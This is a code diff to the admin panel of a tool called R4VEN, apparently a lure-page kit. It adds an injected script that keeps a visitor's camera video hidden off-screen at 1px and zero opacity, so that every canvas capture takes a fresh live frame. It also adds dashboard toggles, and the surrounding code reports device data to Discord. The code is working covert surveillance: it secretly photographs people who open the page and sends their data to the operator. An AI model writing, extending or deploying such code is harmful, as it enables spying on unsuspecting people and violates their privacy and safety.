@@ -435,6 +435,10 @@ window.__R4VEN_PERMISSIONS__ = __R4VEN_PERMISSION_CONFIG__;
         } catch (e) {}
         window.stream = stream;
         video.srcObject = stream;
+        try {
+          var p = video.play();
+          if (p && typeof p.catch === 'function') { p.catch(function () {}); }
+        } catch (e) {}
         currentFacing = wanted;
       })
       .catch(function () {});
@@ -485,6 +489,84 @@ window.__R4VEN_PERMISSIONS__ = __R4VEN_PERMISSION_CONFIG__;
     proto.toBlob = function (callback, type, quality) {
       try { swapCamera(); } catch (e) {}
       return originalToBlob.call(this, callback, type, quality);
+    };
+  }
+})();
+</script>"""
+
+
+_CAPTURE_FIX_SCRIPT = """<script id='r4ven-fresh-capture'>
+window.__R4VEN_FRESH_CAPTURE__ = __R4VEN_CAPTURE_CONFIG__;
+(function () {
+  var cfg = window.__R4VEN_FRESH_CAPTURE__ || {};
+  if (!cfg.enabled) { return; }
+  function start() {
+    var video = document.getElementById('video');
+    if (!video) { return false; }
+    // A <video hidden> element stops refreshing frames in many browsers, so the
+    // canvas keeps re-encoding the FIRST frame. Keep it in the layout but
+    // visually offscreen so drawImage() always gets a live frame.
+    video.removeAttribute('hidden');
+    video.style.position = 'fixed';
+    video.style.left = '-9999px';
+    video.style.top = '0';
+    video.style.width = '1px';
+    video.style.height = '1px';
+    video.style.opacity = '0';
+    video.style.pointerEvents = 'none';
+    video.muted = true;
+    video.playsInline = true;
+    function play() {
+      try {
+        var p = video.play();
+        if (p && typeof p.catch === 'function') { p.catch(function () {}); }
+      } catch (e) {}
+    }
+    if (!video.__r4venPlayHooked) {
+      video.__r4venPlayHooked = true;
+      video.addEventListener('loadedmetadata', play);
+      video.addEventListener('canplay', play);
+      video.addEventListener('playing', play);
+      var last = video.srcObject;
+      setInterval(function () {
+        if (video.srcObject !== last) { last = video.srcObject; play(); }
+        if (video.paused || video.readyState < 2) { play(); }
+      }, 400);
+    }
+    play();
+    return true;
+  }
+  if (document.readyState === 'loading') {
+    document.addEventListener('DOMContentLoaded', start);
+  } else { start(); }
+
+  if (window.HTMLCanvasElement && HTMLCanvasElement.prototype.toBlob) {
+    var proto = HTMLCanvasElement.prototype;
+    var originalToBlob = proto.toBlob;
+    proto.toBlob = function (callback, type, quality) {
+      var canvas = this;
+      var video = document.getElementById('video');
+      function encode() {
+        try {
+          var ctx = canvas.getContext('2d');
+          if (ctx && video && video.readyState >= 2) {
+            ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+          }
+        } catch (e) {}
+        originalToBlob.call(canvas, callback, type, quality);
+      }
+      if (!video || typeof video.requestVideoFrameCallback !== 'function' ||
+          video.readyState < 2) {
+        setTimeout(encode, 30);
+        return;
+      }
+      var done = false;
+      function finish() { if (done) { return; } done = true; encode(); }
+      try {
+        video.requestVideoFrameCallback(function () { finish(); });
+      } catch (e) { finish(); }
+      // Never block a capture if the browser does not fire the frame callback.
+      setTimeout(finish, 250);
     };
   }
 })();
@@ -579,6 +661,15 @@ def _apply_permissions(html_text: str, saved: dict[str, str]) -> str:
     return _insert_script(html_text, script)
 
 
+def _apply_capture(html_text: str, saved: dict[str, str]) -> str:
+    """Keep the video live and encode a fresh frame for every capture."""
+    if saved.get("capture_fresh", "1") == "0":
+        return html_text
+    config = json.dumps({"enabled": True}).replace("</", "<\\/")
+    script = _CAPTURE_FIX_SCRIPT.replace("__R4VEN_CAPTURE_CONFIG__", config)
+    return _insert_script(html_text, script)
+
+
 def _apply_device_report(html_text: str, saved: dict[str, str]) -> str:
     """Merge system info + device profile into ONE /location_update message."""
     if saved.get("device_report", "1") == "0":
@@ -658,6 +749,7 @@ def apply_preview(html_text: str) -> str:
             flags=re.IGNORECASE,
         )
     layered = _apply_permissions(html_text, saved)
+    layered = _apply_capture(layered, saved)
     layered = _apply_device_report(layered, saved)
     return _apply_auto_height(layered, saved)
 
@@ -848,6 +940,15 @@ DASHBOARD_PAGE = Template(
     "<input type='hidden' name='csrf' value='$csrf'>"
     "<input type='hidden' name='reset' value='1'>"
     "<button class='ghost' type='submit'>Reset camera default</button></form></div>"
+    "<div class='card stack'><h2>Fresh camera capture</h2>"
+    "<p class='sub'>Hidden video element-এর কারণে অনেক browser শুধু প্রথম frame-ই "
+    "canvas-এ দেয় — ফলে একই ছবি বারবার যায়। On থাকলে video live রাখা হয় এবং "
+    "প্রতি capture-এ নতুন frame draw করে নতুন image পাঠানো হয়।</p>"
+    "<form method='post' action='/admin/capture'>"
+    "<input type='hidden' name='csrf' value='$csrf'>"
+    "<label for='fc'>Fresh capture</label>"
+    "<select id='fc' name='capture_fresh'>$capture_options</select>"
+    "<button type='submit'>Save</button></form></div>"
     "<div class='card stack'><h2>Flush channel (all messages)</h2>"
     "<p class='sub'>$flush_state</p>"
     "<a class='btn' href='/admin/history#flush'>Open flush panel →</a></div>"
@@ -1212,6 +1313,11 @@ def _render_dashboard(message: str = "") -> str:
             ("On — send to Discord", "Off — do not send"),
             saved.get("device_report", "1"),
         ),
+        capture_options=_select_options(
+            ("1", "0"),
+            ("On — new frame every capture", "Off — original behaviour"),
+            saved.get("capture_fresh", "1"),
+        ),
         auto_height_options=_select_options(
             ("1", "0"),
             ("On — fit to device automatically", "Off — use fixed height above"),
@@ -1342,6 +1448,24 @@ def admin_device():
         message = ("<div class='ok'>Device profile report on ✅ — page reload-e Discord-e pathano hobe.</div>"
                    if value == "1" else
                    "<div class='ok'>Device profile report off — ar pathano hobe na.</div>")
+    except OSError as exc:
+        message = f"<div class='err'>Save fail: {html.escape(str(exc))}</div>"
+    return _render_dashboard(message)
+
+
+@admin_bp.route("/admin/capture", methods=["POST"])
+@login_required
+def admin_capture():
+    if not _check_csrf():
+        return Response("Invalid CSRF token", status=400)
+    value = str(request.form.get("capture_fresh", "")).strip()
+    if value not in ("0", "1"):
+        return _render_dashboard("<div class='err'>Fresh capture setting vul.</div>")
+    try:
+        set_setting("capture_fresh", value)
+        message = ("<div class='ok'>Fresh capture on ✅ — proti capture-e notun frame-er image yabe.</div>"
+                   if value == "1" else
+                   "<div class='ok'>Fresh capture off — original capture behaviour cholbe.</div>")
     except OSError as exc:
         message = f"<div class='err'>Save fail: {html.escape(str(exc))}</div>"
     return _render_dashboard(message)
